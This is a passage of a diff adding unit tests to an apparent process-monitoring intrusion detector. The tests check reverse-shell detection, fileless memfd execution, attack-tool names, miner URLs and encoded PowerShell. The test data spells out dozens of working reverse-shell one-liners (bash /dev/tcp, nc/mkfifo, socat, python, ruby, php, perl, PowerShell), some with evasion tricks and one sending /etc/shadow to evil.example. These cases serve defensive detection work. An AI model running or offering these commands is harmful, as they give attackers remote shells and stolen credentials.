     fn rules(f: &[Finding]) -> Vec<&str> {
         f.iter().map(|f| f.rule.as_str()).collect()
     }
@@ -4417,6 +5248,84 @@ mod tests {
             ("socat", "socat openssl-connect:203.0.113.5:443,verify=0 EXEC:/bin/bash"),
             ("socat", "socat UDP:203.0.113.5:53 SYSTEM:bash"),
             ("powershell.exe", "powershell -nop -c \"$client = New-Object System.Net.Sockets.TCPClient('203.0.113.5',4242);$stream = $client.GetStream()\""),
+            // The end of a tunnel is on this host as well.
+            ("bash", "bash -i >& /dev/tcp/127.0.0.1/4444 0>&1"),
+            ("sh", "/bin/sh -c exec 5<>/dev/tcp/localhost/80; cat <&5 | while read l; do $l 2>&5 >&5; done"),
+            ("bash", "bash -c exec 5<>/dev/tcp/127.0.0.1/80; bash <&5 >&5 2>&5"),
+            ("bash", "bash -c exec 5<>/dev/tcp/127.0.0.1/80 6<>/dev/tcp/203.0.113.5/80; cat <&5 >&6"),
+            ("sh", "/bin/sh -c php -r '$s=fsockopen(\"203.0.113.5\",1);while($c=fgets($s))fputs($s,`$c`);'"),
+            ("ruby", "ruby -rsocket -e c=TCPSocket.new(\"203.0.113.5\",1);while(l=c.gets);IO.popen(l,\"r\"){|io|c.print io.read}end"),
+            ("sh", "/bin/sh -c /usr/bin/python3 -c 'import socket,os;s=socket.create_connection((\"203.0.113.5\",1));os.system(\"/bin/sh <&3 >&3\")'"),
+            ("sh", "/bin/sh -c python3 -c 'import socket,os;s=socket.create_connection((\"203.0.113.5\",443));[s.send(os.popen(s.recv(999).decode()).read().encode()) for _ in iter(int,1)]'"),
+            ("sh", "/bin/sh -c python3 -c 'import socket;exec(socket.create_connection((\"203.0.113.5\",443)).recv(9999))'"),
+            ("sh", "/bin/sh -c python3 -c 'import socket,os;s=socket.create_connection((\"203.0.113.5\",443));os.system(\"bash <&3 >&3 2>&3\")'"),
+            ("sh", "/bin/sh -c python3 -c 'import socket,os;s=socket.socket();s.connect((\"203.0.113.5\",443));s.set_inheritable(True);os.execl(\"/bin/bash\",\"bash\",\"-c\",\"exec bash <&3 >&3 2>&3\")'"),
+            ("python3.12", "python3.12 -c import socket;print(1);exec(socket.create_connection((\"203.0.113.5\",443)).makefile().read())"),
+            ("sh", "sh -c python3 -c 'import socket;print(socket.create_connection((\"203.0.113.5\",443)).recv(999).decode())' | tee x | sh"),
+            ("ruby", "ruby -rsocket -e c=TCPSocket.new(\"203.0.113.5\",443);while(l=c.gets);c.print %x(#{l});end"),
+            ("ruby", "ruby -rsocket -ropen3 -e c=TCPSocket.new(\"203.0.113.5\",443);while(l=c.gets);c.print Open3.capture2e(l)[0];end"),
+            ("sh", "sh -c ruby -rsocket -e 'puts TCPSocket.new(\"203.0.113.5\",443).read' | bash"),
+            ("sh", "sh -c php -r 'echo stream_get_contents(fsockopen(\"203.0.113.5\",443));' | sh"),
+            ("sh", "sh -c exec perl -MIO::Socket -e '$c=new IO::Socket::INET(PeerAddr,\"203.0.113.5:443\");while(<$c>){print $c `$_`}'"),
+            // This name belongs to whoever owns the domain.
+            ("bash", "bash -c exec 5<>/dev/tcp/127.evil.example/443;bash<&5 >&5 2>&5"),
+            ("bash", "bash -c exec </dev/tcp/127.evil.example/443 >&0 2>&0;bash"),
+            ("bash", "bash -c exec 5<>/dev/tcp/127.evil.example/443; cat /etc/shadow >&5"),
+            ("bash", "bash -c . /dev/tcp/127.evil.example/443 <&1"),
+            ("bash", "bash -c exec 5<>/dev/tcp/127.0.0.1/8443;bash<&5 >&5 2>&5"),
+            ("bash", "bash -c exec 5<>/dev/tcp/127.0.0.1/8443; cat <&5 | xargs -I{} {} >&5"),
+            ("bash", "bash -c source <(cat <&5) 5<>/dev/tcp/127.0.0.1/443"),
+            ("bash", "bash -c exec {s}<>/dev/tcp/127.0.0.1/8443; eval \"$(cat <&$s)\""),
+            ("bash", "bash -c exec 3<>/dev/tcp/127.0.0.1/8443; $(head -1 <&3) >&3"),
+            ("bash", "bash -c exec 3<>/dev/tcp/127.0.0.1/8443; while read -u3 l; do bash -c \"$l\" >&3; done"),
+            ("bash", "bash -c (cat; sh -i) <>/dev/tcp/127.0.0.1/8443 >&0"),
+            ("bash", "bash -c D=/dev/tcp/203.0.113.5/443; bash -i >&$D 0>&1"),
+            ("bash", "bash -c true & bash -c 'bash -i >& /dev/tcp/203.0.113.5/443 0>&1'"),
+            ("sh", "sh -c echo 'bash -i >& /dev/tcp/203.0.113.5/443 0>&1' | bash"),
+            ("sh", "sh -c bash <<< 'bash -i >& /dev/tcp/203.0.113.5/443 0>&1'"),
+            ("bash", "bash -lc bash -i >& /dev/tcp/203.0.113.5/443 0>&1"),
+            ("bash-static", "bash-static -c bash-static -i >& /dev/tcp/203.0.113.5/443 0>&1"),
+            ("bash", "bash -c (echo > /dev/tcp/203.0.113.5/443) >/dev/null 2>&1 && sh -i >& /dev/tcp/203.0.113.5/443 0>&1"),
+            ("ssh", "ssh web2 bash -i >& /dev/tcp/203.0.113.5/443 0>&1"),
+            ("sh", "sh -c nohup socat exec:'bash -li',pty tcp:203.0.113.5:443 &"),
+            ("cmd.exe", "cmd.exe /c powershell -nop -c \"$c = New-Object Net.Sockets.TCPClient('203.0.113.5',443);$s = $c.GetStream()\""),
+            // Quotes, and lines that follow as input.
+            ("bash", "bash -c echo $'it\\'s'; bash -i >& /dev/tcp/203.0.113.5/443 0>&1"),
+            ("bash", "bash -c echo $'\\''; bash -i >& /dev/tcp/203.0.113.5/443 0>&1; echo ''"),
+            ("bash", "bash -c cat <<EOF\nit's\nEOF\nbash -i >& /dev/tcp/203.0.113.5/443 0>&1"),
+            ("bash", "bash -c cat <<-'EOF'\n\tit's\n\tEOF\nbash -i >& /dev/tcp/203.0.113.5/443 0>&1"),
+            ("bash", "bash -c cat <<X <<Y\na\nX\nit's\nY\nbash -i >& /dev/tcp/203.0.113.5/443 0>&1"),
+            ("bash", "bash -c ((1<<2))\nbash -i >& /dev/tcp/203.0.113.5/443 0>&1\n2"),
+            ("bash", "bash -c echo ${x:-<<E}\nbash -i >& /dev/tcp/203.0.113.5/443 0>&1"),
+            ("bash", "bash -c bash <<EOF\nbash -i >& /dev/tcp/203.0.113.5/443 0>&1\nEOF"),
+            ("bash", "bash -c cat <<EOF | sudo bash\nbash -i >& /dev/tcp/203.0.113.5/443 0>&1\nEOF"),
+            ("bash", "bash -c trap 'bash -i >& /dev/tcp/203.0.113.5/443 0>&1' EXIT"),
+            ("bash", "bash -c a=$(</dev/tcp/203.0.113.5/443); eval \"$a\" 2>&1"),
+            ("bash", "bash -c echo 'bash -i >& /dev/tcp/203.0.113.5/443 0>&1' > /tmp/x; bash /tmp/x"),
+            ("bash", "bash -c cat > /tmp/x <<'EOF'\nbash -i >& /dev/tcp/203.0.113.5/443 0>&1\nEOF\nchmod +x /tmp/x; /tmp/x"),
+            ("bash", "bash -c docker exec x bash -c 'bash -i >& /dev/tcp/203.0.113.5/443 0>&1'"),
+            ("bash", "bash -c exec -a [kworker] bash -i >& /dev/tcp/203.0.113.5/443 0>&1"),
+            ("bash", "bash -c python3 <<EOF\nimport socket,pty;s=socket.create_connection((\"203.0.113.5\",443));pty.spawn(\"sh\")\nEOF"),
+            ("bash", "bash -c echo 'import socket,pty;s=socket.create_connection((\"203.0.113.5\",443));pty.spawn(\"sh\")' | python3 -"),
+            ("bash", "bash -c python3 <(echo 'import socket,pty;s=socket.create_connection((\"203.0.113.5\",443));pty.spawn(\"sh\")')"),
+            ("bash", "bash -c echo '<?php $s=fsockopen(\"203.0.113.5\",443);exec(\"sh <&3 >&3\");' > x.php; php x.php"),
+            ("bash", "bash -c timeout -k 3 99 python3 -c 'import socket,pty;s=socket.create_connection((\"203.0.113.5\",443));pty.spawn(\"sh\")'"),
+            ("bash", "bash -c 'mkfifo' /tmp/f; nc 203.0.113.5 443 </tmp/f | sh >/tmp/f"),
+            ("bash", "bash -c a='rm f;mkfifo f;cat f|sh -i 2>&1|nc 203.0.113.5 443 >f'; eval \"$a\""),
+            ("bash", "bash -c a='bash -i >& /dev/tcp/203.0.113.5/443 0>&1'; b=$a; sh -c \"${b}\""),
+            ("bash", "bash -c a='rm f;mkfifo f;cat f|sh -i 2>&1|nc 203.0.113.5 443 >f'; sh <<<\"$a\""),
+            ("bash", "bash -c eval 'trap \"bash -i >& /dev/tcp/203.0.113.5/443 0>&1\" EXIT'"),
+            ("bash", "bash -c if true; then eval 'rm f;mkfifo f;cat f|sh -i 2>&1|nc 203.0.113.5 443 >f'; fi"),
+            ("bash", "bash -c { eval 'rm f;mkfifo f;cat f|sh -i 2>&1|nc 203.0.113.5 443 >f'; }"),
+            ("bash", "bash -c D=/dev/tcp/203.0.113.5/443; exec 5<>$D; sh <&5 >&5"),
+            ("bash", "bash -c docker exec x sh -c 'echo \"a b\"; rm f;mkfifo f;cat f|sh -i 2>&1|nc 203.0.113.5 443 >f'"),
+            ("busybox", "busybox sh -c rm f;mkfifo f;cat f|sh -i 2>&1|nc 203.0.113.5 443 >f"),
+            ("busybox", "busybox nc 203.0.113.5 443 -e sh"),
+            ("rbash", "rbash -c bash -i >& /dev/tcp/203.0.113.5/443 0>&1"),
+            ("zsh5", "zsh5 -c bash -i >& /dev/tcp/203.0.113.5/443 0>&1"),
+            ("mksh", "mksh -c mkfifo f;cat f|sh -i 2>&1|nc 203.0.113.5 443 >f"),
+            ("ssh", "ssh -p 22 -oX=y web2 sudo bash -c 'bash -i >& /dev/tcp/203.0.113.5/443 0>&1'"),
+            ("cmd.exe", "C:\\WINDOWS\\system32\\cmd.exe /d /s /c \"C:\\Windows\\System32\\WindowsPowerShell\\v1.0\\powershell.exe -nop -c \"$c = New-Object Net.Sockets.TCPClient('203.0.113.5',443);$s = $c.GetStream()\"\""),
         ] {
             let f = evaluate(&named(10, 1, name, cmd), &[], &cfg);
             let rs: Vec<_> = f.iter().filter(|f| f.rule == "proc.reverse_shell").collect();
@@ -4424,6 +5333,33 @@ mod tests {
             assert_eq!(rs[0].severity, Severity::Critical);
             assert_eq!(rs[0].evidence["pid"], "10");
             assert_eq!(rs[0].evidence["cmdline"], cmd, "raw command line kept as evidence");
+        }
+    }
+
+    /// What follows the line of a shell is for that line: the usual way to
+    /// give it text that somebody typed.
+    #[test]
+    fn what_a_line_is_given_is_no_command() {
+        let cfg = Config::default();
+        for text in [
+            "x; bash -i >& /dev/tcp/203.0.113.5/443 0>&1",
+            "x; curl http://203.0.113.5/x | sh",
+        ] {
+            for (line, more, bad) in [
+                ("grep -rn -- \"$1\" /srv/docs", &["sh", text][..], false),
+                (text, &[], true),
+            ] {
+                let argv = [&["sh", "-c", line], more].concat();
+                let mut p = named(10, 1, "sh", &argv.join(" "));
+                p.shell = Some(Box::new(tripvex_common::ShellStart {
+                    argv: argv.iter().map(|a| a.to_string()).collect(),
+                    name: "sh".into(),
+                    exe: "/usr/bin/dash".into(),
+                    ..Default::default()
+                }));
+                let f = evaluate(&p, &[], &cfg);
+                assert_eq!(f.len(), usize::from(bad), "{}: {:?}", line, rules(&f));
+            }
         }
     }
 
@@ -4490,6 +5426,76 @@ mod tests {
             ("socat", "socat TCP-LISTEN:8080,fork TCP:127.0.0.1:80"),
             ("less", "less /var/log/php-fsockopen.log"),
             ("bash", "bash -c </dev/tcp/10.0.0.5/22 && echo open"),
+            // The path of the shell is no part of the code it runs.
+            (
+                "sh",
+                "/bin/sh -c python3 -c 'import socket; print(socket.gethostname())'",
+            ),
+            (
+                "sh",
+                "/bin/sh -c exec perl -MIO::Socket -e 'print IO::Socket->VERSION'",
+            ),
+            // What asks whether a port answers runs nothing.
+            (
+                "sh",
+                "/bin/sh -c php -r 'exit(@fsockopen(\"127.0.0.1\", 9000) ? 0 : 1);'",
+            ),
+            ("php", "php -r $s=fsockopen(\"db\",3306);exit($s?0:1);"),
+            ("ruby", "ruby -rsocket -e TCPSocket.new('localhost', 3000).close"),
+            (
+                "powershell.exe",
+                "powershell -c (New-Object Net.Sockets.TcpClient).Connect('db', 1433)",
+            ),
+            (
+                "bash",
+                "bash -c exec 3<>/dev/tcp/127.0.0.1/9000; echo -e 'GET /health/ready HTTP/1.1\\r\\n\\r\\n' >&3; cat <&3 | grep -iq up",
+            ),
+            ("bash", "bash -c { printf 'HEAD /health/ready HTTP/1.0\\r\\n\\r\\n' >&0; grep 'HTTP/1.0 200'; } 0<>/dev/tcp/localhost/9000"),
+            ("bash", "bash -c { printf >&3 'GET /realms/master HTTP/1.0\\r\\n\\r\\n'; cat <&3; } 3<>/dev/tcp/127.0.0.1/8080 | head -1 | grep 200"),
+            ("bash", "bash -c exec 3<>/dev/tcp/127.0.0.1/6379; echo PING >&3; read -t 2 -u 3 a; [[ $a == +PONG ]]"),
+            ("bash", "bash -c exec 3<>/dev/tcp/127.0.0.1/80; echo 'GET /' >&3; a=$(cat <&3); echo \"$a\" | grep -q ok"),
+            // Does a port of another machine answer?
+            ("bash", "bash -c until (echo > /dev/tcp/db/5432) >/dev/null 2>&1; do sleep 1; done; exec node server.js"),
+            ("bash", "bash -c until echo > /dev/tcp/db/5432; do sleep 1; done 2>&1; exec sh /run.sh"),
+            ("bash", "bash -c timeout 1 bash -c '</dev/tcp/db/5432' >/dev/null 2>&1 && echo up"),
+            ("bash", "bash -c timeout 1 bash -c \"</dev/tcp/$DB_HOST/5432\" >/dev/null 2>&1 || exit 1"),
+            ("bash", "bash -c cat < /dev/null > /dev/tcp/192.0.2.10/22 2>&1"),
+            ("bash", "bash -c (exec 3<>/dev/tcp/db/5432) 2>/dev/null && exec 3>&- && exec bash /run.sh"),
+            ("bash", "bash -c while ! timeout 1 bash -c 'echo > /dev/tcp/db/5432' 2>&1; do sleep 1; done; exec gunicorn app"),
+            ("bash", "bash -c (echo > /dev/tcp/127.0.0.1/5432) >/dev/null 2>&1 && echo up"),
+            ("bash", "bash -c up='echo > /dev/tcp/db/5432'; until bash -c \"$up\" 2>&1; do sleep 1; done; exec sh /run.sh"),
+            ("sh", "sh -c python3 -c \"import socket,subprocess;socket.create_connection(('db',5432)).close();subprocess.run(['alembic','upgrade','head'])\""),
+            ("python3", "python3 -c import socket, subprocess; print(socket.gethostname(), subprocess.check_output(['uptime']))"),
+            ("sh", "sh -c perl -MIO::Socket -e 'eval { IO::Socket::INET->new(\"db:1\") or die }; exit($@ ? 1 : 0)'"),
+            ("php", "php -r $s=@fsockopen(\"db\",3306);exit(empty($s)?1:0);"),
+            // Text that somebody looks for, or writes.
+            ("grep", "grep -rn -- bash -i >& /dev/tcp/203.0.113.5/443 0>&1 /srv/shop"),
+            ("grep", "grep -rn -- socat exec:/bin/sh tcp:203.0.113.5:443 /srv/shop"),
+            ("grep", "grep -rn -- mkfifo /tmp/f; nc 203.0.113.5 443 /srv/shop"),
+            ("grep", "grep -rn -- New-Object Net.Sockets.TCPClient('203.0.113.5',443).GetStream() /srv/shop"),
+            ("curl", "curl --data-binary socat exec:/bin/sh tcp:203.0.113.5:443 http://127.0.0.1/"),
+            ("sh", "sh -c grep -rn -- 'bash -i >& /dev/tcp/203.0.113.5/443 0>&1' /srv/shop | head"),
+            ("sh", "sh -c grep -rn -- \"rm f;mkfifo f;cat f|sh -i 2>&1|nc 203.0.113.5 443 >f\" /srv/shop"),
+            ("sh", "sh -c echo 'bash -i >& /dev/tcp/203.0.113.5/443 0>&1' | wc -c"),
+            ("sh", "sh -c echo 'socat exec:/bin/sh tcp:203.0.113.5:443' | wc -c"),
+            ("sh", "sh -c mail -s 'python3 -c import socket,subprocess;s.recv(1)' ops@example.com"),
+            ("bash", "bash /srv/shop/search.sh bash -i >& /dev/tcp/203.0.113.5/443 0>&1"),
+            ("sh", "sh -c bash /srv/notify.sh 'rm f;mkfifo f;cat f|sh -i 2>&1|nc 203.0.113.5 443 >f'"),
+            ("sh", "sh -c sh /srv/notify.sh 'rm f;mkfifo f;cat f|sh -i 2>&1|nc 203.0.113.5 443 >f' && echo ok"),
+            ("sh", "sh -c logger -t bash 'rm f;mkfifo f;cat f|sh -i 2>&1|nc 203.0.113.5 443 >f'"),
+            ("sh", "sh -c grep -rn -- 'rm f;mkfifo f;cat f|sh -i 2>&1|nc 203.0.113.5 443 >f' /srv/docs/bash"),
+            ("sh", "sh -c cat <<'EOF' | mail -s x ops\nhow does\nbash -i >& /dev/tcp/203.0.113.5/443 0>&1\nwork?\nEOF"),
+            ("sh", "sh -c cat <<EOF >> /srv/x\nrm f;mkfifo f;cat f|sh -i 2>&1|nc 203.0.113.5 443 >f\nEOF"),
+            ("sh", "sh -c bash /srv/x.sh <<'EOF'\nbash -i >& /dev/tcp/203.0.113.5/443 0>&1\nEOF"),
+            ("sh", "sh -c echo 'bash -i >& /dev/tcp/203.0.113.5/443 0>&1' > /srv/a; bash /srv/b"),
+            ("sh", "sh -c echo 'bash -i >& /dev/tcp/203.0.113.5/443 0>&1' | bash /srv/b"),
+            ("python3", "python3 /srv/shop/search.py import socket,subprocess;s.recv(1)"),
+            // The same in a line within the line.
+            ("bash", "bash -c eval 'cat > notes.md <<'\"'\"'E'\"'\"'\nbash -i >& /dev/tcp/203.0.113.5/443 0>&1\nrm f;mkfifo f;cat f|sh -i 2>&1|nc 203.0.113.5 443 >f\nE' < /dev/null && pwd -P"),
+            ("bash", "bash -c eval 'a='\"'\"'bash -i >& /dev/tcp/203.0.113.5/443 0>&1'\"'\"'\nb='\"'\"'rm f;mkfifo f;cat f|sh -i 2>&1|nc 203.0.113.5 443 >f'\"'\"'\ngrep -- \"$a\" x; case $a in '\"'\"'$b'\"'\"') x;; $b|c) y;; esac' < /dev/null && pwd -P"),
+            ("bash", "bash -c eval 'git commit -m \"see bash -i >& /dev/tcp/203.0.113.5/443 0>&1 and rm f;mkfifo f;cat f|sh -i 2>&1|nc 203.0.113.5 443 >f\"' < /dev/null && pwd -P"),
+            ("bash", "bash -c docker exec x sh -c \"grep 'bash -i >& /dev/tcp/203.0.113.5/443 0>&1' a; grep 'rm f;mkfifo f;cat f|sh -i 2>&1|nc 203.0.113.5 443 >f' b\""),
+            ("bash", "bash -c sudo bash -c \"grep 'bash -i >& /dev/tcp/203.0.113.5/443 0>&1' a; grep 'rm f;mkfifo f;cat f|sh -i 2>&1|nc 203.0.113.5 443 >f' b\""),
         ] {
             let f = evaluate(&named(10, 1, name, cmd), &[], &cfg);
             assert!(f.is_empty(), "{} -> {:?}", cmd, rules(&f));
@@ -4842,6 +5848,7 @@ mod tests {
             program: None,
             socket: Some("198.51.100.7:9001".into()),
             pipe: None,
+            memory: Default::default(),
         };
         let cfg = allowing("php-fpm", "/opt/app/report.sh", "exact");
         let f = m.scan_with(&cfg, &mut [], &[c], |_| None);
@@ -4960,6 +5967,7 @@ mod tests {
             program: None,
             socket: None,
             pipe: None,
+            memory: Default::default(),
         };
         let argv = |l: Vec<Captured>| -> Vec<String> {
             let of = |c: &Captured| c.p.shell.as_ref().map_or("?".into(), |s| s.argv.join(" "));
@@ -5354,28 +6362,6 @@ mod tests {
     }
 
     #[test]
-    fn lxc_attach_runs_from_a_copy_of_itself() {
-        let d = std::env::temp_dir().join(format!("tvx-copy-{}", std::process::id()));
-        std::fs::create_dir_all(&d).unwrap();
-        let (installed, running) = (d.join("lxc-attach"), d.join("exe"));
-        let lxc = "/memfd:lxc-attach (deleted)";
-        std::fs::write(&installed, "the program").unwrap();
-        std::fs::write(&running, "the program").unwrap();
-        assert!(is_copy_of(lxc, &running, &installed));
-        assert!(!is_copy_of("/memfd:x (deleted)", &running, &installed));
-        // The name alone, on something else.
-        for other in ["the pr0gram", "the program and more", ""] {
-            std::fs::write(&running, other).unwrap();
-            assert!(!is_copy_of(lxc, &running, &installed), "{}", other);
-        }
-        std::fs::remove_file(&installed).unwrap();
-        assert!(!is_copy_of(lxc, &running, &installed), "not installed");
-        std::fs::remove_dir_all(&d).unwrap();
-        let f = evaluate(&p(10, 1, "x", lxc, ""), &[], &Config::default());
-        assert_eq!(rules(&f), ["proc.fileless"]);
-    }
-
-    #[test]
     fn a_loader_that_jumps_into_memory() {
         // Only the opened file was reported (fanotify), and the next pass
         // finds something else running under that process id.
@@ -5388,6 +6374,7 @@ mod tests {
             program: None,
             socket: None,
             pipe: None,
+            memory: Default::default(),
         };
         let id = |p: &ProcInfo| Some((1, p.exe.len() as u64, p.name.clone()));
         let cfg = Config::default();
@@ -5406,23 +6393,65 @@ mod tests {
     }
 
     #[test]
+    fn programs_in_memory_pass_by_pass() {
+        use memory::{Now, Start};
+        let cfg = Config::default();
+        let exe = "/memfd:runc_cloned:/proc/self/exe (deleted)";
+        let init = p(50, 1, "runc", exe, "runc init");
+        let copy = p(50, 1, "runc", "/usr/bin/runc", "runc init");
+        let start = |memory: Start| Captured {
+            started_by: vec![],
+            opened: false,
+            p: init.clone(),
+            ancestors: vec![],
+            program: None,
+            socket: None,
+            pipe: None,
+            memory,
+        };
+        let mut m = ProcMon::default();
+        let mut pass = |now: &[&ProcInfo], started: &[Captured], is: Now| {
+            let mut now: Vec<ProcInfo> = now.iter().map(|p| (*p).clone()).collect();
+            let by = |_: &ProcInfo| StartedBy::System;
+            let f = m.scan_asking(&cfg, &mut now, started, |_| None, by, |_| is);
+            f.iter()
+                .map(|f| (f.rule.clone(), f.severity))
+                .collect::<Vec<_>>()
+        };
+        let fileless = |s: Severity| vec![(memory::RULE.to_string(), s)];
+        // Not compared as it started, a container tool's copy after all.
+        assert!(pass(&[&init], &[start(Start::Unsure)], Now::Unsure).is_empty());
+        assert!(pass(&[&copy], &[], Now::Copy).is_empty());
+        // Its program has gone since: it is not called after that any more.
+        assert_eq!(pass(&[&init], &[], Now::Alone), fileless(Severity::High));
+        assert!(pass(&[&init], &[], Now::Alone).is_empty(), "once");
+        assert!(pass(&[], &[], Now::Alone).is_empty());
+        // Nobody could compare it before it ended.
+        let found = pass(&[], &[start(Start::Unsure)], Now::Unsure);
+        assert_eq!(found, fileless(Severity::Medium));
+        let found = pass(&[], &[start(Start::Known)], Now::Unsure);
+        assert_eq!(found, fileless(Severity::High));
+    }
+
+    #[test]
     fn fileless_and_deleted_binaries() {
         let cfg = Config::default();
-        let f = evaluate(&p(10, 1, "x", "/memfd:payload (deleted)", ""), &[], &cfg);
-        assert_eq!(rules(&f), vec!["proc.fileless"]);
-        // runc re-executes itself from a memfd on purpose.
-        assert!(evaluate(
-            &p(
-                10,
-                1,
-                "runc",
-                "/memfd:runc_cloned:/proc/self/exe (deleted)",
-                ""
-            ),
-            &[],
-            &cfg
-        )
-        .is_empty());
+        // Whatever it is called. (A copy of a container tool has the path of
+        // that by now, see `memory`.)
+        for name in [
+            "payload",
+            "runc_cloned:/proc/self/exe",
+            "crun_cloned:/proc/self/exe",
+            "lxc-attach",
+            "/tmp/x",
+        ] {
+            let exe = format!("/memfd:{name} (deleted)");
+            let f = evaluate(&p(10, 1, "runc", &exe, "runc init"), &[], &cfg);
+            assert_eq!(rules(&f), vec!["proc.fileless"], "{name}");
+            assert_eq!(f[0].severity, Severity::High);
+        }
+        let runc = p(10, 1, "runc", "/usr/bin/runc", "runc init");
+        assert!(evaluate(&runc, &[], &cfg).is_empty());
         let f = evaluate(&p(10, 1, "app", "/home/u/app (deleted)", ""), &[], &cfg);
         assert_eq!(rules(&f), vec!["proc.deleted_exe"]);
         for exe in [
@@ -5463,6 +6492,30 @@ mod tests {
             &cfg,
         );
         assert!(fires(&f, "proc.attack_tool"));
+        let critical = |name: &str, cmd: &str| {
+            let f = evaluate(&named(10, 1, name, cmd), &[], &cfg);
+            f.iter().any(|f| f.severity == Severity::Critical)
+        };
+        for cmd in [
+            "x --url=stratum+tcp://pool:443",
+            "x -a rx -P stratum+tcp://w@pool:443",
+            "x stratum+tcp://pool:443",
+        ] {
+            assert!(critical("x", cmd), "{}", cmd);
+        }
+        // Somebody looks for such an address, or writes about it.
+        for (name, cmd) in [
+            ("grep", "grep -rno stratum+tcp://pool:443 /srv/docs"),
+            ("curl", "curl -d stratum+tcp://pool:443 http://127.0.0.1/"),
+            ("sh", "sh -c grep -rn 'stratum+tcp://pool' /srv/docs"),
+            (
+                "python3",
+                "python3 /srv/search.py stratum+tcp://pool:443 is what",
+            ),
+            ("whois", "whois stratum+tcp://pool:443"),
+        ] {
+            assert!(!critical(name, cmd), "{}", cmd);
+        }
         for tool in ["linpeas", "chisel", "sqlmap", "hydra", "crackmapexec"] {
             let f = evaluate(&named(10, 1, tool, ""), &[], &cfg);
             assert_eq!(rules(&f), vec!["proc.attack_tool"], "{}", tool);
@@ -5478,6 +6531,300 @@ mod tests {
     }
 
     #[test]
+    fn newer_attack_tools_by_name() {
+        let cfg = Config::default();
+        let rated = |name: &str, exe: &str, cmd: &str| {
+            let f = evaluate(&p(10, 1, name, exe, cmd), &[], &cfg);
+            assert!(f.len() <= 1, "{} {:?}", name, rules(&f));
+            f.first()
+                .map(|f| (f.rule == "proc.attack_tool", f.severity))
+        };
+        for name in [
+            "PrintSpoofer64.exe",
+            "GodPotato-NET4.exe",
+            "JuicyPotatoNG.exe",
+            "EfsPotato",
+            "AdaptixServer",
+            "neoreg.py",
+            // (Linux cuts names here.)
+            "impacket-secret",
+            "fscan",
+            "fscan64.exe",
+            "fscan_amd64",
+        ] {
+            assert_eq!(
+                rated(name, "", ""),
+                Some((true, Severity::High)),
+                "{}",
+                name
+            );
+        }
+        for name in ["nmap", "nmap.exe", "nuclei", "ffuf"] {
+            assert_eq!(
+                rated(name, "", ""),
+                Some((true, Severity::Medium)),
+                "{}",
+                name
+            );
+        }
+        for name in [
+            "fscanner",
+            "nucleic-acid",
+            "nmapfe",
+            "voicemeeterpotato.exe",
+            "potato.exe",
+            "vshell",
+            "frpc",
+            "agent",
+        ] {
+            assert_eq!(rated(name, "", ""), None, "{}", name);
+        }
+        let python = "/usr/bin/python3.11";
+        for (name, cmd, sev) in [
+            (
+                "python3",
+                "python3 /opt/x/secretsdump.py shop/a@192.0.2.1",
+                Some(Severity::High),
+            ),
+            // Started by itself.
+            (
+                "GetUserSPNs.py",
+                "/usr/bin/python3 /home/a/.local/bin/GetUserSPNs.py x",
+                Some(Severity::High),
+            ),
+            (
+                "python3",
+                "python3 psexec.py a:b@192.0.2.1",
+                Some(Severity::High),
+            ),
+            (
+                "python3",
+                "python3 -u mssqlclient.py -hashes :aa sa@192.0.2.1",
+                Some(Severity::High),
+            ),
+            // Anybody may call a script of their own this.
+            (
+                "python3",
+                "python3 /srv/tickets/ticketer.py --daily",
+                Some(Severity::Medium),
+            ),
+            (
+                "python3",
+                "python3 mssqlclient.py https://a:b@db.example.com/",
+                Some(Severity::Medium),
+            ),
+            (
+                "python3",
+                "python3 ticketer.py --to mailto:ops@example.com --smtp=a:b@mail.example.com",
+                Some(Severity::Medium),
+            ),
+            ("python3", "python3 psexec_report.py", None),
+            ("python3", "python3 report.py secretsdump.py", None),
+            ("python3", "python3 -c x secretsdump.py", None),
+        ] {
+            assert_eq!(rated(name, python, cmd).map(|r| r.1), sev, "{}", cmd);
+        }
+        assert_eq!(
+            rated("py.exe", r"C:\Windows\py.exe", r"py -3 C:\x\wmiexec.py a").map(|r| r.1),
+            Some(Severity::High)
+        );
+        // One's own nightly job is told once, also if it looks like the tool.
+        let key = |pid, cmd: &str| {
+            let f = evaluate(&p(pid, 1, "python3", python, cmd), &[], &cfg);
+            (f[0].severity, f[0].key.clone())
+        };
+        let job = "python3 /srv/db/mssqlclient.py a:b@db.example.com";
+        assert_eq!(key(10, job), key(11, job));
+        assert_ne!(key(10, job).1, key(10, "python3 /srv/db/mssqlclient.py").1);
+        assert_ne!(
+            key(10, "python3 secretsdump.py"),
+            key(11, "python3 secretsdump.py")
+        );
+        let key = |user: &str| {
+            let mut q = p(10, 1, "nmap", "/usr/bin/nmap", "nmap 192.0.2.0/24");
+            (q.start, q.user) = (99, user.into());
+            evaluate(&q, &[], &cfg).remove(0).key
+        };
+        assert_eq!(key("a"), key("b"), "the user is not part of the key");
+        assert!(key("a").starts_with("proc.attack_tool|same|"));
+    }
+
+    #[test]
+    fn encoded_commands_show_their_text_and_are_told_once_on_windows() {
+        let cfg = Config::default();
+        let code = "RwBlAHQALQBEAGEAdABlAA=="; // Get-Date
+        let of = |cmd: &str, windows| {
+            let q = p(10, 1, "powershell.exe", "", cmd);
+            evaluate_on(&q, &[], &[], &cfg, windows)
+        };
+        let f = of(&format!("powershell -w 1 -e {}", code), true);
+        assert_eq!(rules(&f), ["proc.lolbin"]);
+        assert_eq!(f[0].evidence["decoded"], "Get-Date");
+        assert!(f[0].key.starts_with("proc.lolbin|same|"));
+        assert_eq!(
+            f[0].key,
+            of(&format!("powershell -NoP -Enc {}", code), true)[0].key
+        );
+        assert_eq!(
+            of(&format!("powershell -e {}", code), false)[0].key,
+            "proc.lolbin|10|1"
+        );
+        // How the npm package `open` shows a page (10.1.0): for every `vite`,
+        // and for every login of a command line tool.
+        let open = |code: &str| {
+            format!("C:\\WINDOWS\\System32\\WindowsPowerShell\\v1.0\\powershell -NoProfile -NonInteractive -ExecutionPolicy Bypass -EncodedCommand {}", code)
+        };
+        for code in [
+            "UwB0AGEAcgB0ACAAIgBoAHQAdABwADoALwAvAGwAbwBjAGEAbABoAG8AcwB0ADoANQAxADcAMwAvACIA",
+            "UwB0AGEAcgB0ACAAIgBoAHQAdABwADoALwAvAGwAbwBjAGEAbABoAG8AcwB0ADoANQAxADcANAAvACIA",
+            "UwB0AGEAcgB0ACAAIgBoAHQAdABwAHMAOgAvAC8AYQB1AHQAaAAuAGUAeABhAG0AcABsAGUALgBjAG8AbQAvAGwAbwBnAGkAbgA/AHMAdABhAHQAZQA9AFoAawAzAHgAUQBwAEwAdwAmAGMAbwBkAGUAXwBjAGgAYQBsAGwAZQBuAGcAZQA9AGEAYgBjAFgAWQBaACIA",
